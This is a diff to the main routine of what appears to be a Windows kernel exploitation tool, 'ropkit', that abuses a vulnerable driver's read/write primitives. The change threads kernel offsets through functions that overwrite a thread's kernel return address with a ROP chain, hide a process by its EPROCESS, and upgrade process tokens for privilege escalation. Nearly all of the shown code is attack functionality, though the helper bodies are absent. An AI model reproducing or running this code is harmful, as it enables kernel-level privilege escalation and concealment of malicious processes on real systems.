@@ -7,6 +7,14 @@ using namespace std;
 int main(int argc, char** argv) {
     VulnerableDriver driver;
 
+    kerneloffsets offsets = { 0 };
+
+    if (!initoffset(offsets)) {
+        printf("offsets init failed, likely missing the attached dlls.\n");
+        return 1;
+    }
+
+
 
     driver.EnablePrimitives();
     printf("if you got this far your driver prim works :)\n");
@@ -41,19 +49,19 @@ int main(int argc, char** argv) {
         printf("[+] Created the \"dummy thread\"!\n");
 
 
-        UINT64 tidaddr = tidfinder(driver, tid);
+        UINT64 tidaddr = tidfinder(driver, tid, offsets);
         printf("tid found: %llx\n", tidaddr);
 
-        UINT64 stackbase = stackbasefinder(driver, tidaddr);
+        UINT64 stackbase = stackbasefinder(driver, tidaddr, offsets);
         printf("stack base of thread: %llx\n", stackbase);
         
-        UINT64 ntobase = getntoskrnlbase(driver);
+        UINT64 ntobase = getntoskrnlbase(driver, offsets);
         printf("nroskrnlbase: %llx\n", ntobase);
 
-        UINT64 targetret = targetretaddress(driver, stackbase, ntobase);
+        UINT64 targetret = targetretaddress(driver, stackbase, ntobase, offsets);
         printf("target return address to overwrite: %llx\n", targetret);
 
-        ropreturn(driver, ntobase, targetret, (UINT64)getthreadHandle);
+        ropreturn(driver, ntobase, targetret, (UINT64)getthreadHandle, offsets);
         ResumeThread(getthreadHandle);
         printf("thread ended and it worked :) \n");
     }
@@ -61,26 +69,28 @@ int main(int argc, char** argv) {
     else if (mode == "hide" && argc == 3) {
         int pid = stoi(argv[2]);
         printf("[+] If you are going to upgrade token, ensure you use upaddr with the following address.\n");
-        UINT64 eprocess = getprocessbypid(driver, pid);
+        UINT64 eprocess = getprocessbypid(driver, pid, offsets); //token here too
         printf("patch by running: .\\ropkit.exe unhide %llx\n", eprocess);
         printf("or upgrade the same pid by running .\\ropkit.exe upaddr %llx\n", eprocess);
-        hideprocessbypid(driver, pid);
+        hideprocessbypid(driver, pid, offsets); //token here too
     }
+
+
     else if (mode == "unhide" && argc == 3) { 
         UINT64 addr = stoull(argv[2], nullptr, 16);
-        unhidebyaddr(driver, addr);
+        unhidebyaddr(driver, addr, offsets);
         printf("patched! \n");
     }
 
     else if (mode == "upgrade" && argc == 3) {
         int pid = stoi(argv[2]);
-        tokenupgrader(driver, pid);
+        tokenupgrader(driver, pid, offsets);
         return 0;
     }
 
     else if (mode == "upaddr" && argc == 3) {
         UINT64 addr = stoull(argv[2], nullptr, 16);
-        tokenupgradebyaddr(driver, addr);
+        tokenupgradebyaddr(driver, addr, offsets);
         return 0;
     }
 
